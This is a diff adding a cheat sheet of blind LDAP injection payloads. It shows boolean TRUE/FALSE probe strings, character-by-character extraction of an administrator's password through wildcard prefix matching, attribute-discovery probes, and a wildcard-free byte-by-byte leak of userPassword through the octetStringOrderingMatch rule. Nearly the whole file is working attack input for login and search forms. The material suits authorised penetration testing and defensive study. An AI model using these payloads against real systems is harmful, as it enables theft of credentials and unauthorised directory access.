@@ -1,0 +1,34 @@
+# Blind LDAP injection — boolean oracle + char-by-char extraction. Confirm a TRUE/FALSE pair with
+# DIFFERENT responses before extracting (that pair is the proof; a lone error is not).
+
+# --- confirm blindness: force TRUE vs FALSE ---
+# TRUE  (data returned / "logged-in" / result shown):
+*)(objectClass=*))(&objectClass=void
+#   -> (&(objectClass=*)(objectClass=*))(&objectClass=void)(type=Pepi*))
+# FALSE (no data):
+void)(objectClass=void))(&objectClass=void
+#   -> (&(objectClass=void)(objectClass=void))(&objectClass=void)(type=Pepi*))
+
+# --- char-by-char extraction with the * wildcard (prefix match) ---
+# Presence:      *)(sn=administrator)(password=*
+# Then walk each position; keep the char whose query returns TRUE, extend the prefix:
+#   (&(sn=administrator)(password=A*))   KO
+#   (&(sn=administrator)(password=M*))   OK   -> first char M
+#   (&(sn=administrator)(password=MA*))  KO ...
+# Injected form (into a login/search param):  *)(password=<known><guess>*
+# Alphabet to iterate:  a-z A-Z 0-9  _@{}-/()!"$%=^[]:;
+
+# --- discover valid attributes (inject per candidate; TRUE = attribute exists) ---
+*)(userPassword=*
+*)(sn=*
+*)(cn=*
+*)(mail=*
+# full list in ../wordlists/ldap_attributes.txt
+
+# --- SPECIAL blind WITHOUT '*' : userPassword is an OCTET STRING; use octetStringOrderingMatch ---
+# OID 2.5.13.18 does a big-endian bit-by-bit ordering comparison -> leak the value byte by byte
+# with >=/<= style ordering, no wildcard needed. \xx is one byte.
+userPassword:2.5.13.18:=\xx
+userPassword:2.5.13.18:=\xx\xx
+userPassword:2.5.13.18:=\xx\xx\xx
+#   probe: does userPassword >= \x80 ? narrow each byte by ordering, like a binary search per byte.
